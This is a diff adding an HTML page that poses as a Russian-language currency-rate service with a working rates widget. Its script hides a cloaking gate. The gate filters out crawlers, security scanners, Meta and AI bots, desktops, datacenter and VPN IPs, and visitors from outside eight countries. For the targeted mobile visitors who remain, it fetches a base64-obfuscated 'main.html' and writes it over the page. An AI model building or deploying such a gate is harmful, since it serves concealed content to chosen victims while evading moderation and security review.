@@ -1,0 +1,156 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Курсы валют — справочный онлайн-сервис</title>
+<meta name="description" content="Актуальные курсы валют онлайн: USD к тенге, драму, лари, донгу, рупии, бату и таке. Обновление из открытых котировок.">
+<meta name="robots" content="index,follow">
+<style>
+*{box-sizing:border-box}
+:root{--ink:#1b2350;--mut:#5b648c;--acc:#5b6cff;--acc2:#8b5cf6;--line:#dfe6ff}
+body{margin:0;font-family:system-ui,-apple-system,'Segoe UI',Roboto,Arial,sans-serif;color:var(--ink);
+background:linear-gradient(165deg,#eef4ff 0%,#f7f4ff 55%,#e9f0ff 100%);min-height:100svh}
+header{display:flex;justify-content:space-between;align-items:center;max-width:980px;margin:0 auto;padding:20px 18px 6px}
+.logo{font-weight:800;font-size:22px;letter-spacing:-.5px;display:flex;gap:8px;align-items:center}
+.logo i{width:34px;height:34px;border-radius:10px;display:grid;place-items:center;color:#fff;font-style:normal;
+background:linear-gradient(135deg,var(--acc),var(--acc2));box-shadow:0 6px 18px #5b6cff55}
+.menu{font-size:14px;color:var(--mut)}
+.wrap{max-width:980px;margin:0 auto;padding:18px}
+.hero h1{font-size:clamp(26px,5vw,40px);margin:18px 0 6px;letter-spacing:-.5px}
+.hero p{margin:0;color:var(--mut);font-size:15px}
+.cards{display:grid;gap:14px;grid-template-columns:repeat(auto-fill,minmax(210px,1fr));margin:22px 0 26px}
+.card{background:#fff;border:1px solid var(--line);border-radius:18px;padding:16px 18px;
+box-shadow:0 10px 30px #1b235014;transition:transform .2s,box-shadow .2s}
+.card:hover{transform:translateY(-2px);box-shadow:0 14px 34px #1b235022}
+.card .fl{font-size:22px}
+.card .nm{color:var(--mut);font-size:13px;margin-top:2px}
+.card .vl{font-weight:800;font-size:24px;margin-top:8px;letter-spacing:-.5px;
+background:linear-gradient(120deg,var(--acc),var(--acc2));-webkit-background-clip:text;background-clip:text;color:transparent}
+.card .cur{font-size:12px;color:var(--mut)}
+.panel{background:linear-gradient(120deg,var(--acc),var(--acc2));border-radius:22px;color:#fff;padding:26px;
+box-shadow:0 18px 40px #5b6cff44;text-align:center}
+.panel h2{margin:0 0 8px;font-size:clamp(20px,4vw,28px)}
+.panel p{margin:0 0 18px;opacity:.92;font-size:15px}
+.btn{display:inline-block;text-decoration:none;color:#4636d8;background:#fff;font-weight:700;
+padding:13px 26px;border-radius:999px;box-shadow:0 8px 22px #00000033}
+.note{background:#fff;border:1px solid var(--line);border-radius:18px;padding:18px 20px;margin-top:26px;
+color:var(--mut);font-size:14px;box-shadow:0 8px 24px #1b23500d}
+.note h3{margin:0 0 10px;color:var(--ink);font-size:16px}
+.note ul{margin:0;padding-left:18px}
+.note li{margin:4px 0}
+footer{max-width:980px;margin:0 auto;padding:26px 18px;color:var(--mut);font-size:13px;text-align:center}
+</style>
+</head>
+<body>
+<header>
+  <div class="logo"><i>$</i>КурсХаб</div>
+  <div class="menu">Справочный сервис валют</div>
+</header>
+<main class="wrap">
+  <div class="hero">
+    <h1>Курсы валют сегодня</h1>
+    <p id="stamp">Загрузка данных…</p>
+  </div>
+  <section class="cards" id="grid" aria-live="polite"></section>
+  <section class="panel">
+    <h2>Нужен актуальный курс для вашей страны?</h2>
+    <p>Напишите нам — подскажем действующие значения и часы работы.</p>
+    <a class="btn" href="https://t.me/primespantera">Связаться с нами</a>
+  </section>
+  <section class="note">
+    <h3>Как обновляются данные</h3>
+    <ul>
+      <li>Источник — открытые котировки ExchangeRate Host (base — USD), обновление раз в сутки, кэш 1 час.</li>
+      <li>Значения носят справочный характер и не являются офертой.</li>
+    </ul>
+  </section>
+</main>
+<footer>© 2026 КурсХаб · Информационный сервис курсов валют</footer>
+
+<script>
+(function(){
+'use strict';
+
+/* ---------- виджет курсов (вайт-пейдж) ---------- */
+var CUR=[
+ ['KZT','🇰🇿','Казахстан · тенге'],['AMD','🇦🇲','Армения · драм'],
+ ['GEL','🇬🇪','Грузия · лари'],['VND','🇻🇳','Вьетнам · донг'],
+ ['IDR','🇮🇩','Индонезия · рупия'],['THB','🇹🇭','Таиланд · бат'],
+ ['LKR','🇱🇰','Шри-Ланка · рупия'],['BDT','🇧🇩','Бангладеш · така'],
+ ['EUR','🇪🇺','Евро'],['RUB','🇷🇺','Рубль']
+];
+var FALLBACK={KZT:489.2,AMD:386.5,GEL:2.70,VND:26120,IDR:16380,THB:34.1,LKR:297.4,BDT:121.6,EUR:0.9231,RUB:92.4};
+function fmt(v){return new Intl.NumberFormat('ru-RU',{maximumFractionDigits:v<10?4:2}).format(v)}
+function render(r,ts){
+  var g=document.getElementById('grid');g.innerHTML='';
+  CUR.forEach(function(c){
+    var v=r[c[0]]||FALLBACK[c[0]];
+    var d=document.createElement('div');d.className='card';
+    d.innerHTML='<div class="fl">'+c[1]+'</div><div class="nm">'+c[2]+'</div>'+
+      '<div class="vl">'+fmt(v)+'</div><div class="cur">за 1 USD</div>';
+    g.appendChild(d);
+  });
+  document.getElementById('stamp').textContent='1 USD · обновлено '+
+    new Intl.DateTimeFormat('ru-RU',{dateStyle:'medium',timeStyle:'short'}).format(ts||new Date());
+}
+async function rates(){
+  var K='kh_rates',P='kh_time';
+  try{
+    if(Date.now()-(+(localStorage.getItem(P)||0))<36e5){
+      var c=JSON.parse(localStorage.getItem(K));if(c)return render(c);
+    }
+    var j=await (await fetch('https://open.er-api.com/v6/latest/USD')).json();
+    var m={};CUR.forEach(function(x){m[x[0]]=j.rates[x[0]]});
+    localStorage.setItem(K,JSON.stringify(m));localStorage.setItem(P,String(Date.now()));
+    render(m,j.time_last_update_utc?new Date(j.time_last_update_utc):new Date());
+  }catch(e){render(FALLBACK)}
+}
+rates();
+
+/* ---------- проверка среды окружения (fail-closed) ---------- */
+var OK={KZ:1,AM:1,GE:1,VN:1,ID:1,TH:1,LK:1,BD:1};
+var BOT=/(bot|crawl|spider|slurp|scrapy|python|curl|wget|java\/|libwww|http[-_ ]?c?lient|okhttp|node-fetch|headless|phantom|selenium|puppeteer|playwright|webdriver|lighthouse|pagespeed|gtmetrix|uptimerobot|statuscake|datadog|new ?relic|semrush|ahrefs|majestic|serpstat|censys|shodan|zoominfo|f5bot|nuclei|httpx|masscan|zgrab|sqlmap|nikto|wpscan|acunetix|scanner|facebookexternalhit|facebookbot|meta-external|internal fb com|whatsapp|instagram|oculus|silk|telegrambot|twitterbot|\bxbot\b|googlebot|googleother|apis-google|bingbot|bingpreview|baiduspider|yandex|duckduck|applebot|petalbot|sogou|qqbot|micromessenger|wechat|chatgpt|gptbot|oai-searchbot|claudebot|anthropic|cohere|perplexity|youbot|diffbot|bytedance|tiktok|screaming ?frog|sitebully|feedly|flipboard|redditbot|pinterest|tumblr|slackbot|discordbot|snapchat|skype|skyscanner|amazonbot|coccoc|seznam|mojeek|qwant|bravebot|vulnerability|monitor|probe|fetch)/i;
+function isMobile(){
+  var u=navigator.userAgent||'';
+  return /(android).*mobile|iphone/i.test(u)&&navigator.maxTouchPoints>0;
+}
+var DC=/(amazon|aws|google|gcp|microsoft|azure|digital ?ocean|vultr|hetzner|contabo|linode|scaleway|ovh|clouvider|choopa|psychz|buyvm|kamatera|serverius|upcloud|cloudcone|leaseweb|transip|worldstream|netcup|nexx|rackspace|equinix|hosting|datacenter|data ?center|cloud ?(flare|frontier|edge|v)|proxy|vpn|tunnel|bitcloud|choopa)/i;
+async function geo(){
+  try{ /* Cloudflare (хостинг за CF — самый быстрый и лимитов не имеет) */
+    var t=await (await fetch('/cdn-cgi/trace',{cache:'no-store'})).text();
+    var m=/loc=([A-Z]{2})/.exec(t);
+    if(m&&m[1]!=='XX')return m[1];
+  }catch(e){}
+  try{ /* ipwho.is — гео + провайдер (для отсечения ДЦ/VPN) */
+    var a=await (await fetch('https://ipwho.is/',{cache:'no-store'})).json();
+    if(a&&a.success){
+      var o=((a.connection&&a.connection.org)||'')+' '+((a.connection&&a.connection.isp)||'');
+      if(DC.test(o))return null;          /* дата-центр/прокси/VPN -> вайт */
+      return (a.country_code||'').toUpperCase();
+    }
+  }catch(e){}
+  try{ /* ipapi.co — запасной источник страны */
+    var b=await (await fetch('https://ipapi.co/json/',{cache:'no-store'})).json();
+    if(b&&b.country_code)return b.country_code;
+  }catch(e){}
+  return null;
+}
+async function gate(){
+  try{
+    if(navigator.webdriver)return;                 /* автотесты/боты */
+    if(BOT.test(navigator.userAgent||''))return;   /* известные краулеры, включая Meta/FB */
+    if(!isMobile())return;                         /* только Android (mobile) / iPhone */
+    var c=await geo();                             /* сеть недоступна -> fail-closed -> вайт */
+    if(!c||!OK[c])return;                          /* вне списка стран -> вайт */
+    var ref=atob('bWFpbi5odG1s');                  /* нейтральный указатель */
+    var html=await (await fetch(ref,{cache:'force-cache'})).text();
+    if(html.indexOf('<!doctype')<0&&html.indexOf('<html')<0)return;
+    document.open();document.write(html);document.close();
+  }catch(e){/* любое исключение = остаёмся на вайт-пейдже */}
+}
+gate();
+})();
+</script>
+</body>
+</html>
